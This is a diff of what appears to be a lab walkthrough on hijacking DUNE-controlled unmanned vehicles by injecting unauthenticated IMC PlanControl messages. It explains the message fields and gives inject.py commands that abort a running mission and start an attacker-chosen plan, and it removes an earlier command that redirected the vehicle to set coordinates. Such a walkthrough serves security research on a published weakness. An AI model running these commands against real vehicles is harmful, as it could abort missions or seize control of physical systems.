@@ -2,20 +2,25 @@
 
 ## Real-world threat
 
-An attacker on the same network (or RF channel) sends PlanControl or
-Goto messages to the vehicle. DUNE executes whatever it receives — no
-handshake, no session token, no source validation. The attacker can
-abort a mission, redirect the vehicle to arbitrary coordinates, or
-flood it with conflicting commands.
+An attacker on the same network (or RF channel) sends PlanControl
+messages to the vehicle. DUNE's Plan Engine processes PlanControl
+from any source with no handshake, session token, or authentication.
 
-Solnor et al. (2022, JFR) demonstrated this in field experiments:
-a laptop on the same WiFi sent PlanControl messages that overrode
-the legitimate operator's commands.
+Solnor et al. (2022, JFR) demonstrated this in field experiments
+on a real USV: a laptop on the same WiFi sent spoofed commands that
+overrode the legitimate operator.
 
-PlanControl (mgid 559) fields: type (request=0, reply=1), op
-(start=0, stop=1), request_id, plan_id, flags, arg, info.
-All plaintext. Source address is whatever the sender puts in the
-header.
+The command flow in normal operation:
+1. Neptus uploads a plan via PlanDB (mgid 556)
+2. Neptus starts it via PlanControl (mgid 559, op=start)
+3. DUNE's Plan Engine (entity 54) executes it
+
+PlanControl fields: type (request=0, reply=1), op (start=0,
+stop=1), request_id, plan_id, flags, arg, info. All plaintext.
+Source address is whatever the sender puts in the header.
+
+Neptus uses IMC address `0x5841` with src_ent=0. The vehicle
+accepts PlanControl regardless of source address.
 
 
 ## Discover the vehicle's IMC address
@@ -51,17 +56,23 @@ python3 inject.py --target 10.10.10.11:6002 --src 0x4000 \
 ```
 
 
-## Attack 3 — direct Goto
+## Attack 3 — hijack with a different plan
 
-Redirect the vehicle to arbitrary coordinates without uploading a
-plan:
+First, start a legitimate plan from Neptus. Then abort it and
+start a different one that was previously uploaded:
 
 ```bash
-python3 inject.py --target 10.10.10.11:6002 --src 0x4000 \
-  goto --lat 38.7223 --lon -9.1393 --depth 0 --speed 1.5
+python3 inject.py --target 10.10.10.11:6002 --src 0x4000 --count 1 \
+  plancontrol --op stop --plan-id ""
+sleep 1
+python3 inject.py --target 10.10.10.11:6002 --src 0x4000 --count 1 \
+  plancontrol --op start --plan-id "other-plan"
 ```
 
-On a real vehicle, this sends it to Lisbon.
+The vehicle stops its current mission and executes a plan the
+attacker chose. On a real vehicle, plans are uploaded via PlanDB
+first. If no plan with that ID exists, DUNE reports an error
+but the original mission is already aborted.
 
 
 ## Attack 4 — command flood
